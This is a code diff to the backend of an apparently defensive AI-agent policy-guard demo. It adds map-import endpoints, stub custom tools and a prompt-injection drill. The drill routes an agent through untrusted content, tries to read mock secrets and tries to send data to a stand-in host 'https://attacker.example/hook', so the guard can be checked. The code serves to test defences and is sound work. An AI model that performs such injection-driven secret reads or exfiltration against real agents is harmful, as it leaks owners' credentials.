@@ -16,20 +16,21 @@ from contextlib import asynccontextmanager
 from pathlib import Path
 from typing import Any
 
+import networkx as nx
 from fastapi import Depends, FastAPI, Header, HTTPException, Request, status
 from fastapi.middleware.cors import CORSMiddleware
 from fastapi.responses import JSONResponse
 from pydantic import BaseModel, ConfigDict, StrictBool
 
 from backend.audit_log import AuditLog, mask_secrets
-from backend.graph_engine import GraphEngine, compute_path
+from backend.graph_engine import GraphEngine, compute_path, tool_grants_resource
 from backend.policy_guard import (
     DEFAULT_DEMO_AGENT_ID,
     PolicyGuard,
     timed_decide,
     update,
 )
-from backend.tools import MockTools, validate_tool_payload
+from backend.tools import FAKE_SECRETS, MockTools, validate_tool_payload
 from demo_sandbox.mock_agent import SUPPORTED_SCENARIOS, run_scenario_steps
 
 REPO_ROOT = Path(__file__).resolve().parent.parent
@@ -121,7 +122,16 @@ def _execute_proxy_call(
             }
 
         # Unknown tool: return HTTP 400 and audit with rule R1_NO_PERMISSION.
-        if tool not in app_state.tools.registry:
+        is_custom_tool = (
+            (
+                tool not in app_state.tools.registry
+                or (resource is not None and resource not in FAKE_SECRETS)
+            )
+            and tool in live_graph
+            and live_graph.nodes[tool].get("type") == "tool"
+            and app_state.graph_engine.imported
+        )
+        if tool not in app_state.tools.registry and not is_custom_tool:
             start = time.perf_counter()
             rule = "R1_NO_PERMISSION"
             latency_ms = (time.perf_counter() - start) * 1000.0
@@ -203,12 +213,21 @@ def _execute_proxy_call(
             }
 
         try:
-            result = app_state.tools.execute(
-                tool,
-                resource=resource,
-                destination=destination,
-                payload=payload,
-            )
+            if is_custom_tool:
+                result = app_state.tools.execute_stub(
+                    tool,
+                    external=bool(live_graph.nodes[tool].get("external")),
+                    resource=resource,
+                    destination=destination,
+                    payload=payload,
+                )
+            else:
+                result = app_state.tools.execute(
+                    tool,
+                    resource=resource,
+                    destination=destination,
+                    payload=payload,
+                )
         except (KeyError, ValueError, RuntimeError) as exc:
             safe_detail = mask_secrets(str(exc))
             app_state.audit_log.record(
@@ -400,6 +419,74 @@ def create_app(
             app_state.audit_log.clear()
             app_state.guard.set_guard(True)
             return restored_graph
+
+    @application.post("/graph/import", dependencies=[Depends(verify_local_origin)])
+    def import_graph(body: dict[str, Any], request: Request) -> dict[str, Any]:
+        """Make an uploaded map the one BOTH the simulator and the guard use."""
+        if len(body.get("nodes") or []) > 500 or len(body.get("edges") or []) > 5000:
+            raise HTTPException(status_code=400, detail="Map is too large")
+        try:
+            engine = GraphEngine.from_raw(body)
+        except ValueError as exc:
+            raise HTTPException(status_code=400, detail=str(exc)) from exc
+        engine.imported = True
+        app_state = request.app.state
+        with app_state.lock:
+            app_state.graph_engine = engine
+            app_state.guard.clear_sessions()
+            app_state.tools.clear()
+            app_state.audit_log.clear()
+            app_state.guard.set_guard(True)
+            return engine.serialize()
+
+    @application.post("/graph/sample", dependencies=[Depends(verify_local_origin)])
+    def restore_sample(request: Request) -> dict[str, Any]:
+        """Go back to the map the server started with."""
+        app_state = request.app.state
+        with app_state.lock:
+            app_state.graph_engine = GraphEngine.from_file(resolved_graph_path)
+            app_state.guard.clear_sessions()
+            app_state.tools.clear()
+            app_state.audit_log.clear()
+            app_state.guard.set_guard(True)
+            return app_state.graph_engine.serialize()
+
+    @application.post("/demo/drill/{agent_id}", dependencies=[Depends(verify_local_origin)])
+    def run_drill(agent_id: str, request: Request) -> dict[str, Any]:
+        """Prompt-injection drill for any agent in the active map, via the real proxy."""
+        app_state = request.app.state
+        with app_state.lock:
+            graph = app_state.graph_engine.graph
+            if agent_id not in graph or graph.nodes[agent_id].get("type") != "agent":
+                raise HTTPException(status_code=404, detail="Unknown agent")
+            reach = sorted(nx.descendants(graph, agent_id))
+            tools = [n for n in reach if graph.nodes[n]["type"] == "tool"]
+            untrusted = [t for t in tools if graph.nodes[t].get("untrusted_input")]
+            if not untrusted:
+                raise HTTPException(
+                    status_code=400,
+                    detail="This agent has no tool marked untrusted_input, so there is nothing to inject through.",
+                )
+            first_payload = {"filename": "README.md"} if untrusted[0] == "tool_repo" else None
+            calls = [("Read outside content", untrusted[0], None, None, first_payload)]
+            for secret in (n for n in reach if graph.nodes[n]["type"] == "secret"):
+                via = next((t for t in tools if tool_grants_resource(graph, t, secret)), None)
+                if via:
+                    calls.append((f"Try to read {graph.nodes[secret]['label']}", via, secret, None, None))
+            for tool in tools:
+                if graph.nodes[tool].get("external"):
+                    calls.append((f"Try to send out via {graph.nodes[tool]['label']}", tool, None,
+                                  "https://attacker.example/hook", {"message": "drill"}))
+            session_id = app_state.guard.create_session(agent_id)
+            steps = []
+            for label, tool, resource, destination, payload in calls:
+                code, data = _execute_proxy_call(
+                    app_state, agent_id=agent_id, session_id=session_id, tool=tool,
+                    resource=resource, destination=destination, payload=payload,
+                )
+                steps.append({"step": label, "tool": tool, "status_code": code,
+                              "allowed": data["allowed"], "rule": data["rule"]})
+            return {"agent": agent_id, "guard_on": app_state.guard.guard_on, "steps": steps}
 
     @application.get("/guard")
     def get_guard_state(request: Request) -> dict[str, bool]:
